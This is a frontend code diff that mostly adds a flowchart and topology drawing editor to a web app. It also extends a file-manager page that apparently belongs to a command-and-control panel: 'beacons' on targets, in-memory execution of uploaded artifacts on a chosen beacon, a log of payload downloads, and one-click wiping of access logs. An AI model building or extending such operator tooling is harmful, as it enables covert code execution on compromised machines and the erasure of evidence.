+  }, [markDirty, renderScene, pushHistory])
+
+  useEffect(() => {
+    const onKeyDown = (event) => {
+      const tag = document.activeElement?.tagName
+      if (tag === 'INPUT' || tag === 'TEXTAREA' || tag === 'SELECT') return
+      const modifier = event.ctrlKey || event.metaKey
+      const key = String(event.key || '').toLowerCase()
+      if (modifier && key === 'z') {
+        event.preventDefault()
+        if (event.shiftKey) redo()
+        else undo()
+        return
+      }
+      if (modifier && key === 'y') {
+        event.preventDefault()
+        redo()
+        return
+      }
+      if ((event.key === 'Delete' || event.key === 'Backspace') && selectionRef.current) {
+        event.preventDefault()
+        deleteSelection()
+      }
+    }
+    window.addEventListener('keydown', onKeyDown)
+    return () => window.removeEventListener('keydown', onKeyDown)
+  }, [deleteSelection, undo, redo])
+
+  const beginInlineNodeEdit = useCallback((node, selectAll = true) => {
+    if (!node) return
+    setInlineEdit({
+      kind: 'node',
+      id: node.id,
+      value: node.text || '',
+      original: node.text || '',
+      selectAll,
+      left: node.type === 'text' ? node.x : node.x + 6,
+      top: node.type === 'text' ? node.y : node.y + 6,
+      width: node.type === 'text' ? Math.max(node.w, 180) : Math.max(40, node.w - 12),
+      height: node.type === 'text' ? Math.max(node.h, 36) : Math.max(32, node.h - 12),
+      color: node.color || DRAWING_DEFAULT_COLOR,
+      fontSize: node.type === 'text' ? (node.fontSize || 24) : Math.max(14, Math.min(node.fontSize || 18, (node.h - 20) / 1.4)),
+      textAlign: node.type === 'text' ? 'left' : 'center',
+    })
+  }, [])
+
+  const beginEdgeLabelEdit = useCallback((edge) => {
+    if (!edge) return
+    const nodeMap = new Map(sceneRef.current.nodes.map(node => [node.id, node]))
+    const geometry = flowEdgeGeometry(edge, nodeMap)
+    if (!geometry) return
+    const mid = flowPolylineMidpoint(geometry.points)
+    setInlineEdit({
+      kind: 'edge',
+      id: edge.id,
+      value: edge.label || '',
+      original: edge.label || '',
+      selectAll: true,
+      left: mid.x - 80,
+      top: mid.y - 16,
+      width: 160,
+      height: 32,
+      color: edge.color || DRAWING_DEFAULT_COLOR,
+      fontSize: 14,
+      textAlign: 'center',
+    })
+  }, [])
+
+  const commitInlineEdit = useCallback(() => {
+    if (!inlineEdit) return
+    const scene = sceneRef.current
+    if (inlineEdit.kind === 'node') {
+      const node = scene.nodes.find(item => item.id === inlineEdit.id)
+      if (node && node.text !== inlineEdit.value) {
+        pushHistory()
+        node.text = inlineEdit.value
+        if (node.type === 'text') {
+          const ctx = canvasRef.current?.getContext('2d')
+          if (ctx) {
+            const size = Number(node.fontSize) || 24
+            ctx.font = `${size}px sans-serif`
+            const lines = String(node.text || '').split('\n')
+            node.w = Math.ceil(Math.max(40, Math.max(...lines.map(line => ctx.measureText(line).width)))) + 8
+            node.h = Math.ceil(size * 1.4 * lines.length) + 4
+          }
+        }
+        markDirty()
+        renderScene()
+      }
+    } else if (inlineEdit.kind === 'edge') {
+      const edge = scene.edges.find(item => item.id === inlineEdit.id)
+      const nextLabel = String(inlineEdit.value || '').trim()
+      if (edge && edge.label !== nextLabel) {
+        pushHistory()
+        edge.label = nextLabel
+        markDirty()
+        renderScene()
+      }
+    }
+    setInlineEdit(null)
+  }, [inlineEdit, markDirty, renderScene, pushHistory])
+
+  const cancelInlineEdit = () => {
+    inlineCancelRef.current = true
+    setInlineEdit(null)
+  }
+
+  const handleInlineBlur = () => {
+    if (inlineCancelRef.current) {
+      inlineCancelRef.current = false
+      return
+    }
+    commitInlineEdit()
+  }
+
+  const handleInlineKeyDown = (event) => {
+    if (event.key === 'Escape') {
+      event.preventDefault()
+      cancelInlineEdit()
+    } else if (event.key === 'Enter' && !event.shiftKey) {
+      event.preventDefault()
+      commitInlineEdit()
+    }
+  }
+
+  useEffect(() => {
+    if (!inlineEdit) return undefined
+    const frame = requestAnimationFrame(() => {
+      const editor = inlineEditorRef.current
+      if (!editor) return
+      editor.focus()
+      if (inlineEdit.selectAll) editor.select()
+      else editor.setSelectionRange(editor.value.length, editor.value.length)
+    })
+    return () => cancelAnimationFrame(frame)
+  }, [inlineEdit?.kind, inlineEdit?.id])
+
+  const editSelection = () => {
+    const selected = selectionRef.current
+    if (!selected) return
+    if (selected.type === 'node') {
+      const node = sceneRef.current.nodes.find(item => item.id === selected.id)
+      if (node) beginInlineNodeEdit(node, true)
+    } else if (selected.type === 'edge') {
+      const edge = sceneRef.current.edges.find(item => item.id === selected.id)
+      if (edge) beginEdgeLabelEdit(edge)
+    }
+  }
+
+  const startStroke = (event) => {
+    if (event.button !== undefined && event.button !== 0) return
+    event.preventDefault()
+    const canvas = canvasRef.current
+    if (!canvas) return
+    try { canvas.focus({ preventScroll: true }) } catch { /* ignore */ }
+    const point = pointFromEvent(event)
+    if (tool === 'select') {
+      const selected = selectionRef.current
+      if (selected?.type === 'node') {
+        const activeNode = sceneRef.current.nodes.find(item => item.id === selected.id)
+        if (activeNode) {
+          const resizeCorner = { x: activeNode.x + activeNode.w, y: activeNode.y + activeNode.h }
+          if (Math.hypot(point.x - resizeCorner.x, point.y - resizeCorner.y) <= 15 / (zoomRef.current || 1)) {
+            resizeRef.current = { active: true, id: activeNode.id, startX: point.x, startY: point.y, w: activeNode.w, h: activeNode.h, historyPushed: false }
+            try { canvas.setPointerCapture(event.pointerId) } catch { /* ignore */ }
+            setMessage('拖动右下角黄色控制点调整节点大小')
+            return
+          }
+          for (const side of ['left', 'right', 'top', 'bottom']) {
+            const anchor = flowSideAnchor(activeNode, side)
+            if (Math.hypot(point.x - anchor.x, point.y - anchor.y) <= 13 / (zoomRef.current || 1)) {
+              connectRef.current = { active: true, fromId: activeNode.id, fromSide: side, targetId: '', pointer: { x: point.x, y: point.y } }
+              try { canvas.setPointerCapture(event.pointerId) } catch { /* ignore */ }
+              renderScene()
+              setMessage('拖到目标节点上松开即可快速连线')
+              return
+            }
+          }
+        }
+      }
+      const node = hitFlowNode(point)
+      if (node) {
+        applySelection({ type: 'node', id: node.id })
+        dragRef.current = { active: true, id: node.id, offsetX: point.x - node.x, offsetY: point.y - node.y, historyPushed: false }
+        try { canvas.setPointerCapture(event.pointerId) } catch { /* ignore */ }
+        setMessage('拖动节点调整位置；拖四边蓝点快速连线；双击或按“编辑文字”修改文字')
+        return
+      }
+      const edge = hitFlowEdge(point)
+      if (edge) {
+        applySelection({ type: 'edge', id: edge.id })
+        setMessage('已选中连线；双击编辑标签，Delete 删除')
+        return
+      }
+      applySelection(null)
+      const wrap = canvasWrapRef.current
+      if (!wrap) return
+      try { canvas.setPointerCapture(event.pointerId) } catch { /* ignore */ }
+      panningRef.current = {
+        active: true,
+        startX: event.clientX,
+        startY: event.clientY,
+        scrollLeft: wrap.scrollLeft,
+        scrollTop: wrap.scrollTop,
+      }
+      return
+    }
+    if (tool === 'pen') {
+      currentStrokeRef.current = { id: drawingUid('stroke'), color, width: Number(brush), points: [[point.x, point.y]] }
+      try { canvas.setPointerCapture(event.pointerId) } catch { /* ignore */ }
+      renderScene()
+      return
+    }
+    if (tool === 'eraser') {
+      eraserRef.current = true
+      eraserPushedRef.current = false
+      try { canvas.setPointerCapture(event.pointerId) } catch { /* ignore */ }
+      eraseAt(point)
+      return
+    }
+    if (tool === 'text') {
+      const text = String(nodeText || '').trim() || '文字'
+      const size = Math.max(12, Number(fontSize) || 24)
+      const ctx = canvas.getContext('2d')
+      ctx.font = `${size}px sans-serif`
+      const lines = text.split('\n')
+      const width = Math.ceil(Math.max(40, Math.max(...lines.map(line => ctx.measureText(line).width))) + 8)
+      const height = Math.ceil(size * 1.4 * lines.length) + 4
+      pushHistory()
+      const expansion = ensureCanvasArea(point.x, point.y, point.x + width, point.y + height)
+      const node = {
+        id: drawingUid('text'),
+        type: 'text',
+        x: drawingSnap(drawingClamp(point.x + expansion.addLeft, 0, expansion.width - 40)),
+        y: drawingSnap(drawingClamp(point.y + expansion.addTop, 0, expansion.height - 30)),
+        w: width,
+        h: height,
+        text,
+        color,
+        fontSize: size,
+      }
+      sceneRef.current.nodes.push(node)
+      applySelection({ type: 'node', id: node.id })
+      markDirty()
+      setTool('select')
+      renderScene()
+      beginInlineNodeEdit(node, true)
+      setMessage('已添加文字：直接输入内容，Enter 完成，Esc 取消；可拖动位置')
+      return
+    }
+    if (FLOW_SHAPES[tool]) {
+      const spec = FLOW_SHAPES[tool]
+      const label = String(nodeText || '').trim() || spec.label
+      const rawX = point.x - spec.w / 2
+      const rawY = point.y - spec.h / 2
+      pushHistory()
+      const expansion = ensureCanvasArea(rawX, rawY, rawX + spec.w, rawY + spec.h)
+      const x = drawingSnap(drawingClamp(rawX + expansion.addLeft, 0, expansion.width - spec.w))
+      const y = drawingSnap(drawingClamp(rawY + expansion.addTop, 0, expansion.height - spec.h))
+      const node = {
+        id: drawingUid('node'),
+        type: tool,
+        x,
+        y,
+        w: spec.w,
+        h: spec.h,
+        text: label,
+        color,
+        fontSize: spec.fontSize,
+      }
+      sceneRef.current.nodes.push(node)
+      applySelection({ type: 'node', id: node.id })
+      markDirty()
+      setTool('select')
+      renderScene()
+      beginInlineNodeEdit(node, true)
+      setMessage('节点已创建：直接输入文字，Enter 完成；可拖动节点或拖四边蓝点快速连线')
+      return
+    }
+    if (tool === 'edge') {
+      const node = hitFlowNode(point)
+      if (!node) {
+        edgeStartIdRef.current = ''
+        setEdgeStartId('')
+        renderScene()
+        setMessage('请点击一个节点作为连线起点，或选择“选择/拖动”后拖节点蓝点快速连线')
+        return
+      }
+      if (!edgeStartIdRef.current) {
+        edgeStartIdRef.current = node.id
+        setEdgeStartId(node.id)
+        renderScene()
+        setMessage('已选择起点，请点击终点节点')
+        return
+      }
+      if (edgeStartIdRef.current === node.id) {
+        edgeStartIdRef.current = ''
+        setEdgeStartId('')
+        renderScene()
+        setMessage('已取消连线')
+        return
+      }
+      const fromNode = sceneRef.current.nodes.find(item => item.id === edgeStartIdRef.current)
+      const autoSides = fromNode ? flowAutoSides(fromNode, node) : { fromSide: 'right' }
+      const edge = {
+        id: drawingUid('edge'),
+        from: edgeStartIdRef.current,
+        to: node.id,
+        fromSide: autoSides.fromSide,
+        label: String(edgeLabel || '').trim(),
+        color,
+      }
+      pushHistory()
+      sceneRef.current.edges.push(edge)
+      edgeStartIdRef.current = ''
+      setEdgeStartId('')
+      applySelection({ type: 'edge', id: edge.id })
+      markDirty()
+      setTool('select')
+      renderScene()
+      setMessage('连线已创建：拖动节点时连线自动跟随；双击连线可编辑标签')
+    }
+  }
+
+  const moveStroke = (event) => {
+    if (panningRef.current.active) {
+      event.preventDefault()
+      const wrap = canvasWrapRef.current
+      if (!wrap) return
+      const pan = panningRef.current
+      wrap.scrollLeft = pan.scrollLeft - (event.clientX - pan.startX)
+      wrap.scrollTop = pan.scrollTop - (event.clientY - pan.startY)
+      return
+    }
+    const point = pointFromEvent(event)
+    if (connectRef.current.active) {
+      event.preventDefault()
+      connectRef.current.pointer = point
+      const target = hitFlowNode(point)
+      connectRef.current.targetId = target && target.id !== connectRef.current.fromId ? target.id : ''
+      renderScene()
+      return
+    }
+    if (resizeRef.current.active) {
+      event.preventDefault()
+      const node = sceneRef.current.nodes.find(item => item.id === resizeRef.current.id)
+      if (node) {
+        if (!resizeRef.current.historyPushed) {
+          pushHistory()
+          resizeRef.current.historyPushed = true
+        }
+        const rawWidth = Math.max(72, resizeRef.current.w + (point.x - resizeRef.current.startX))
+        const rawHeight = Math.max(54, resizeRef.current.h + (point.y - resizeRef.current.startY))
+        const expansion = ensureCanvasArea(node.x, node.y, node.x + rawWidth, node.y + rawHeight)
+        node.w = Math.max(72, drawingSnap(drawingClamp(rawWidth, 72, expansion.width - node.x)))
+        node.h = Math.max(54, drawingSnap(drawingClamp(rawHeight, 54, expansion.height - node.y)))
+        if (expansion.expanded) setMessage(`画布已自动扩展为 ${expansion.width} × ${expansion.height}`)
+        markDirty()
+        renderScene()
+      }
+      return
+    }
+    if (dragRef.current.active) {
+      event.preventDefault()
+      const node = sceneRef.current.nodes.find(item => item.id === dragRef.current.id)
+      if (node) {
+        if (!dragRef.current.historyPushed) {
+          pushHistory()
+          dragRef.current.historyPushed = true
+        }
+        const desiredX = point.x - dragRef.current.offsetX
+        const desiredY = point.y - dragRef.current.offsetY
+        const expansion = ensureCanvasArea(desiredX, desiredY, desiredX + node.w, desiredY + node.h)
+        node.x = drawingSnap(drawingClamp(desiredX + expansion.addLeft, 0, expansion.width - node.w))
+        node.y = drawingSnap(drawingClamp(desiredY + expansion.addTop, 0, expansion.height - node.h))
+        if (expansion.expanded) setMessage(`画布已自动扩展为 ${expansion.width} × ${expansion.height}，继续拖向边界可无限扩展`)
+        markDirty()
+        renderScene()
+      }
+      return
+    }
+    if (currentStrokeRef.current) {
+      event.preventDefault()
+      currentStrokeRef.current.points.push([point.x, point.y])
+      renderScene()
+      return
+    }
+    if (eraserRef.current) {
+      event.preventDefault()
+      eraseAt(point)
+    }
+  }
+
+  const endStroke = (event) => {
+    if (panningRef.current.active) {
+      panningRef.current.active = false
+      try { canvasRef.current?.releasePointerCapture?.(event.pointerId) } catch { /* ignore */ }
+      return
+    }
+    if (connectRef.current.active) {
+      const connection = connectRef.current
+      const target = hitFlowNode(pointFromEvent(event))
+      if (target && target.id !== connection.fromId) {
+        const edge = {
+          id: drawingUid('edge'),
+          from: connection.fromId,
+          to: target.id,
+          fromSide: connection.fromSide,
+          label: '',
+          color,
+        }
+        pushHistory()
+        sceneRef.current.edges.push(edge)
+        applySelection({ type: 'edge', id: edge.id })
+        markDirty()
+        renderScene()
+        setMessage('快速连线已创建：拖动节点时连线自动跟随；双击连线可编辑标签')
+      } else {
+        setMessage('已取消连线；请把蓝点拖到另一个节点上')
+      }
+      connectRef.current = { active: false, fromId: '', fromSide: 'right', targetId: '', pointer: { x: 0, y: 0 } }
+      renderScene()
+      try { canvasRef.current?.releasePointerCapture?.(event.pointerId) } catch { /* ignore */ }
+      return
+    }
+    if (resizeRef.current.active) {
+      resizeRef.current.active = false
+      markDirty()
+      renderScene()
+      try { canvasRef.current?.releasePointerCapture?.(event.pointerId) } catch { /* ignore */ }
+      return
+    }
+    if (dragRef.current.active) {
+      dragRef.current.active = false
+      markDirty()
+      renderScene()
+      try { canvasRef.current?.releasePointerCapture?.(event.pointerId) } catch { /* ignore */ }
+      return
+    }
+    if (currentStrokeRef.current) {
+      const stroke = currentStrokeRef.current
+      currentStrokeRef.current = null
+      if (stroke.points.length > 1) {
+        pushHistory()
+        sceneRef.current.strokes.push(stroke)
+        markDirty()
+      }
+      renderScene()
+      try { canvasRef.current?.releasePointerCapture?.(event.pointerId) } catch { /* ignore */ }
+      return
+    }
+    if (eraserRef.current) {
+      eraserRef.current = false
+      eraserPushedRef.current = false
+      try { canvasRef.current?.releasePointerCapture?.(event.pointerId) } catch { /* ignore */ }
+    }
+  }
+
+  const handleDoubleClick = (event) => {
+    if (tool !== 'select') return
+    const point = pointFromEvent(event)
+    const node = hitFlowNode(point)
+    if (node) {
+      applySelection({ type: 'node', id: node.id })
+      beginInlineNodeEdit(node, false)
+      setMessage('直接输入节点文字，Enter 完成，Shift+Enter 换行，Esc 取消')
+      return
+    }
+    const edge = hitFlowEdge(point)
+    if (edge) {
+      applySelection({ type: 'edge', id: edge.id })
+      beginEdgeLabelEdit(edge)
+      setMessage('输入连线标签，Enter 完成，Esc 取消')
+    }
+  }
+
+  const clearCanvas = () => {
+    const currentScene = sceneRef.current
+    const hasContent = currentScene.nodes.length > 0 || currentScene.edges.length > 0 || currentScene.strokes.length > 0 || Boolean(currentScene.baseImage)
+    if (hasContent) pushHistory()
+    sceneRef.current = createFlowScene()
+    const resetCanvas = { ...sceneRef.current.canvas }
+    canvasSizeRef.current = resetCanvas
+    gridCanvasRef.current = null
+    setCanvasSize(resetCanvas)
+    pendingViewShiftRef.current = null
+    currentStrokeRef.current = null
+    baseImageObjRef.current = null
+    dragRef.current = { active: false, id: '', offsetX: 0, offsetY: 0, historyPushed: false }
+    resizeRef.current = { active: false, id: '', startX: 0, startY: 0, w: 0, h: 0, historyPushed: false }
+    connectRef.current = { active: false, fromId: '', fromSide: 'right', targetId: '', pointer: { x: 0, y: 0 } }
+    edgeStartIdRef.current = ''
+    setEdgeStartId('')
+    setInlineEdit(null)
+    applySelection(null)
+    markDirty()
+    renderScene()
+    setMessage('画布已清空，等待自动保存')
+  }
+
+  return <>
+    <div className="drawing-workspace">
+      <Panel title="绘图列表" eyebrow="DRAWINGS" className="notebook-list-panel drawing-list-panel" right={<span className="micro">{items.length}</span>}>
+        <div className="drawing-list-toolbar"><button className="primary" onClick={createDrawing} disabled={busy}>＋ 新建流程图</button></div>
+        <div className="drawing-list">
+          {items.map(item => <button key={item.id} className={`drawing-item ${item.id === selectedId ? 'active' : ''}`} onClick={() => switchDrawing(item)}>
+            <div className="drawing-thumb">{item.image ? <img src={item.image} alt="" /> : <span>空白画布</span>}</div>
+            <strong>{item.title || '未命名绘图'}</strong>
+            <small>{item.updated_at?.slice(0, 16) || ''}</small>
+          </button>)}
+          {!items.length && <div className="empty">还没有绘图</div>}
+        </div>
+      </Panel>
+      <Panel title={title || '流程图 / 网络拓扑'} eyebrow="FLOWCHART / TOPOLOGY / ANNOTATION" className="notebook-editor-panel drawing-editor-panel" right={<div className="quick-buttons"><span className={`drawing-save-state ${dirty ? 'dirty' : ''}`}>{dirty ? (saving ? '保存中…' : '等待自动保存') : '已保存'}</span><button className="ghost" onClick={() => saveDrawingNow(false)} disabled={busy || saving}>立即保存</button></div>}>
+        <div className="drawing-editor">
+          <div className="flow-toolbar">
+            <div className="flow-tool-section">
+              <span className="flow-tool-label">工具</span>
+              {FLOW_BASIC_TOOLS.map(([value, label]) => <button key={value} className={tool === value ? 'primary' : 'ghost'} onClick={() => { setTool(value); setMessage('') }}>{label}</button>)}
+            </div>
+            <div className="flow-tool-section">
+              <span className="flow-tool-label">流程图 / 网络拓扑</span>
+              {FLOW_SHAPE_TOOLS.map(([value, label]) => <button key={value} className={tool === value ? 'primary' : 'ghost'} onClick={() => { setTool(value); setMessage('') }}>{label}</button>)}
+            </div>
+            <div className="flow-tool-section flow-tool-options">
+              <label className="drawing-color">颜色<input type="color" value={color} onChange={e => setColor(e.target.value)} /></label>
+              <label className="drawing-brush">粗细<input type="range" min="1" max="24" value={brush} onChange={e => setBrush(Number(e.target.value))} /><span>{brush}px</span></label>
+              {tool === 'text' && <label className="drawing-brush">字号<input type="range" min="12" max="96" value={fontSize} onChange={e => setFontSize(Number(e.target.value))} /><span>{fontSize}px</span></label>}
+              <input className="drawing-text-input" value={nodeText} onChange={e => setNodeText(e.target.value)} placeholder="新节点默认文字（可选）" />
+              {tool === 'edge' && <input className="drawing-text-input" value={edgeLabel} onChange={e => setEdgeLabel(e.target.value)} placeholder="连线标签（可选）" />}
+              <button className="ghost" onClick={undo} disabled={!historyRef.current.past.length} title="Ctrl+Z 撤销">↶ 撤销</button>
+              <button className="ghost" onClick={redo} disabled={!historyRef.current.future.length} title="Ctrl+Y 重做">↷ 重做</button>
+              <button className="ghost" onClick={editSelection} disabled={!selection}>编辑文字</button>
+              <button className="ghost" onClick={deleteSelection} disabled={!selection}>删除选中</button>
+              <button className="ghost" onClick={() => zoomFromCenter(1 / 1.15)} title="缩小画布">－ 缩小</button>
+              <span className="drawing-zoom-value">{Math.round(zoom * 100)}%</span>
+              <button className="ghost" onClick={() => zoomFromCenter(1.15)} title="放大画布">＋ 放大</button>
+              <button className="ghost" onClick={resetZoom} title="恢复 100% 并居中">100%</button>
+              <button className="ghost" onClick={centerCanvasView}>画布居中</button>
+              <button className="ghost danger" onClick={clearCanvas}>清空画布</button>
+            </div>
+            <div className="flow-toolbar-hint">操作：默认“移动/拖动”工具，按住空白区域拖动画布，按住节点拖动节点；鼠标滚轮直接放大/缩小；Shift + 滚轮左右横移；选择图形 → 点击画布放置 → 直接输入文字（Enter 完成）；把节点拖到画布边缘会自动在对应方向扩展画布，可反复上/下/左/右扩展；选中节点后拖四边蓝色圆点到目标节点即可快速连线，拖右下黄色方块缩放；双击节点或连线可编辑文字；Delete 删除选中；Ctrl+Z 撤销 / Ctrl+Y 重做；每秒自动保存</div>
+          </div>
+          <div className="drawing-title-row"><input value={title} onChange={e => { const value = e.target.value; setTitle(value); titleRef.current = value; markDirty() }} placeholder="流程图 / 拓扑图标题" /><button className="ghost danger" onClick={deleteDrawing} disabled={busy}>删除绘图</button></div>
+          <div className="drawing-canvas-wrap" ref={canvasWrapRef}>
+            <div className="drawing-canvas-stage" style={{ width: (canvasSize.w + FLOW_CANVAS_MARGIN * 2) * zoom, height: (canvasSize.h + FLOW_CANVAS_MARGIN * 2) * zoom, backgroundSize: `${FLOW_GRID * zoom}px ${FLOW_GRID * zoom}px`, backgroundPosition: `${12 * zoom}px ${12 * zoom}px` }}>
+              <canvas ref={canvasRef} tabIndex={-1} width={canvasSize.w} height={canvasSize.h} className="drawing-canvas" style={{ position: 'absolute', left: FLOW_CANVAS_MARGIN * zoom, top: FLOW_CANVAS_MARGIN * zoom, width: canvasSize.w * zoom, height: canvasSize.h * zoom, cursor: tool === 'text' ? 'text' : tool === 'select' ? 'grab' : 'crosshair', backgroundColor: '#000000' }} onPointerDown={startStroke} onPointerMove={moveStroke} onPointerUp={endStroke} onPointerCancel={endStroke} onPointerLeave={endStroke} onDoubleClick={handleDoubleClick} />
+              {inlineEdit && <textarea ref={inlineEditorRef} autoFocus className={`flow-inline-editor ${inlineEdit.kind === 'edge' ? 'edge-label' : ''}`} style={{ left: (FLOW_CANVAS_MARGIN + inlineEdit.left) * zoom, top: (FLOW_CANVAS_MARGIN + inlineEdit.top) * zoom, width: inlineEdit.width * zoom, height: inlineEdit.height * zoom, color: inlineEdit.color, fontSize: `${inlineEdit.fontSize * zoom}px`, textAlign: inlineEdit.textAlign }} value={inlineEdit.value} onChange={e => setInlineEdit(prev => prev ? { ...prev, value: e.target.value } : prev)} onBlur={handleInlineBlur} onKeyDown={handleInlineKeyDown} placeholder={inlineEdit.kind === 'edge' ? '连线标签' : '输入文字'} spellCheck={false} />}
+            </div>
+          </div>
+          {message && <div className="hint">{message}</div>}
+        </div>
+      </Panel>
+    </div>
+    {confirmModal}
+  </>
 }
 
 function FileManagerPage({ beacons }) {
@@ -2836,6 +4905,10 @@ function FileManagerPage({ beacons }) {
   const [tickets, setTickets] = useState([])
   const [settings, setSettings] = useState({ ip_allowlist: ['0.0.0.0/0'], allow_browser_upload: true, payload_download_ip_restricted: true })
   const [dataPlane, setDataPlane] = useState({ status: 'stopped', host: '0.0.0.0', port: 61325, public_host: '', public_url: '', error: '' })
+  const [accessLogs, setAccessLogs] = useState([])
+  const [accessSearch, setAccessSearch] = useState('')
+  const [accessMethodFilter, setAccessMethodFilter] = useState('all')
+  const [accessResultFilter, setAccessResultFilter] = useState('all')
   const [dataPlaneForm, setDataPlaneForm] = useState({ host: '0.0.0.0', port: 61325, public_host: '' })
   const [ipDraft, setIpDraft] = useState('')
   const [importOpen, setImportOpen] = useState(false)
@@ -2845,6 +4918,11 @@ function FileManagerPage({ beacons }) {
   const [pushArtifact, setPushArtifact] = useState(null)
   const [pushBeacon, setPushBeacon] = useState('')
   const [pushPath, setPushPath] = useState('')
+  const [memexecArtifact, setMemexecArtifact] = useState(null)
+  const [memexecBeacon, setMemexecBeacon] = useState('')
+  const [memexecTimeout, setMemexecTimeout] = useState(60)
+  const [memexecCompress, setMemexecCompress] = useState(true)
+  const [memexecBusy, setMemexecBusy] = useState(false)
   const [ticketModal, setTicketModal] = useState(null)
   const [ticketIpDraft, setTicketIpDraft] = useState('')
   const [ticketImportOpen, setTicketImportOpen] = useState(false)
@@ -2853,6 +4931,18 @@ function FileManagerPage({ beacons }) {
   const [ticketForm, setTicketForm] = useState(emptyTicketForm)
   const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const onlineBeacons = beacons.filter(item => item.status === 'online')
+  const loadAccessLogs = useCallback(async () => {
+    try { setAccessLogs((await action('data_plane.access_logs', { limit: 300 })) || []) } catch { /* keep previous logs */ }
+  }, [])
+  const clearAccessLogs = async () => {
+    if (!accessLogs.length) return
+    if (!(await confirm('确认一键清除所有访问日志？该操作不可恢复。'))) return
+    try {
+      const result = await action('data_plane.access_logs.clear', {})
+      setAccessLogs([])
+      setMsg(`访问日志已清空：删除 ${result.removed || 0} 条记录`)
+    } catch (err) { setMsg(err.message) }
+  }
   const load = useCallback(async () => {
     try {
       const [f, t, s, d] = await Promise.all([action('file.artifact.list'), action('file.ticket.list'), action('file.settings.get'), action('data_plane.get')])
@@ -2860,7 +4950,8 @@ function FileManagerPage({ beacons }) {
       setDataPlaneForm({ host: d?.host || '0.0.0.0', port: d?.port || 61325, public_host: d?.public_host || '' })
     } catch (err) { setMsg(err.message) }
   }, [])
-  useEffect(() => { load() }, [load])
+  useEffect(() => { load(); loadAccessLogs() }, [load, loadAccessLogs])
+  useEffect(() => { const id = setInterval(loadAccessLogs, 4000); return () => clearInterval(id) }, [loadAccessLogs])
   const uploadBrowser = async (file) => {
     if (!file) return
     setBusy(true); setMsg(`上传 ${file.name} …`)
@@ -2917,6 +5008,27 @@ function FileManagerPage({ beacons }) {
       setPushArtifact(null)
       await load()
     } catch (err) { setMsg(err.message) } finally { setBusy(false) }
+  }
+  const openMemexec = (artifact) => {
+    setMemexecArtifact(artifact)
+    setMemexecBeacon(onlineBeacons[0]?.id || '')
+    setMemexecTimeout(60)
+    setMemexecCompress(true)
+  }
+  const memexecToBeacon = async () => {
+    if (!memexecArtifact || !memexecBeacon) { setMsg('请选择 Beacon 后重试'); return }
+    setMemexecBusy(true); setMsg('')
+    try {
+      const artifactName = memexecArtifact.name || memexecArtifact.artifact_id
+      const result = await action('file.memexec', {
+        beacon_id: memexecBeacon,
+        artifact_id: memexecArtifact.artifact_id,
+        compress: !!memexecCompress,
+        timeout: Number(memexecTimeout || 60),
+      })
+      setMemexecArtifact(null)
+      setMsg(`内存执行任务已下发：${result.task?.id || ''}${result.compressed ? '（zlib 压缩传输）' : ''} · ${artifactName}`)
+    } catch (err) { setMsg(err.message) } finally { setMemexecBusy(false) }
   }
   const addIp = () => {
     const value = ipDraft.trim()
@@ -3069,14 +5181,64 @@ function FileManagerPage({ beacons }) {
     if (n >= 1024) return `${(n / 1024).toFixed(1)} KB`
     return `${n} B`
   }
+  const accessKindLabel = (item) => {
+    const map = {
+      payload_download: '载荷下载',
+      payload_miss: '载荷未命中',
+      file_download: '文件下载',
+      file_upload: '文件上传',
+      file_miss: '文件未命中',
+      upload_miss: '上传未命中',
+      unmatched: '未匹配路由',
+      request: '普通请求',
+      error: '请求异常',
+    }
+    return map[item?.kind] || item?.kind || '未知'
+  }
+  const accessKindClass = (item) => {
+    if (Number(item?.status || 0) >= 400) return 'failed'
+    if (item?.kind === 'payload_download' || item?.kind === 'file_download' || item?.kind === 'file_upload') return 'succeeded'
+    return 'waiting'
+  }
+  const accessIsMiss = (item) => ['payload_miss', 'file_miss', 'upload_miss', 'unmatched'].includes(item?.kind) || Number(item?.status || 0) >= 400
+  const accessIsHit = (item) => !accessIsMiss(item) && Number(item?.status || 0) < 400
+  const accessMethodGroup = (method) => {
+    const value = String(method || '').toUpperCase()
+    return ['GET', 'POST', 'PUT'].includes(value) ? value : 'OTHER'
+  }
+  const accessStats = {
+    total: accessLogs.length,
+    hits: accessLogs.filter(accessIsHit).length,
+    misses: accessLogs.filter(accessIsMiss).length,
+    payloads: accessLogs.filter(item => item.kind === 'payload_download').length,
+    transfers: accessLogs.filter(item => item.kind === 'file_download' || item.kind === 'file_upload').length,
+  }
+  const accessFilterActive = accessSearch.trim() || accessMethodFilter !== 'all' || accessResultFilter !== 'all'
+  const filteredAccessLogs = accessLogs.filter(item => {
+    if (accessMethodFilter !== 'all' && accessMethodGroup(item.method) !== accessMethodFilter) return false
+    if (accessResultFilter === 'hit' && !accessIsHit(item)) return false
+    if (accessResultFilter === 'miss' && !accessIsMiss(item)) return false
+    if (accessResultFilter === 'payload' && item.kind !== 'payload_download') return false
+    if (accessResultFilter === 'transfer' && !['file_download', 'file_upload'].includes(item.kind)) return false
+    const keyword = accessSearch.trim().toLowerCase()
+    if (keyword) {
+      const haystack = [
+        item.timestamp, item.client_ip, item.method, item.url, item.path, item.kind, accessKindLabel(item),
+        item.reason, item.payload_id, item.payload_name, item.beacon_id, item.artifact_id,
+        item.folder, item.filename, item.body_preview, item.user_agent, item.referer,
+      ].filter(Boolean).join(' ').toLowerCase()
+      if (!haystack.includes(keyword)) return false
+    }
+    return true
+  })
   return <><div className="page file-manager-page">
-    <header className="page-head"><div><div className="eyebrow">ARTIFACT VAULT / 61325 TRANSFER PLANE</div><h1>文件管理<span>_</span></h1><p>管理从目标收集的文件、下发到目标的服务端文件，以及 61325 随机传输路径和来源 IP 白名单。</p></div><div className="quick-buttons"><label className="ghost file-upload-label">{busy ? '处理中…' : '上传文件到服务端'}<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadBrowser(file) }} disabled={busy} /></label><button className="ghost" onClick={cleanupRuntime} disabled={busy}>清理运行数据</button><button className="ghost danger" onClick={cleanupLogs} disabled={busy}>单独清理日志</button><button className="ghost" onClick={load}>刷新</button></div></header>
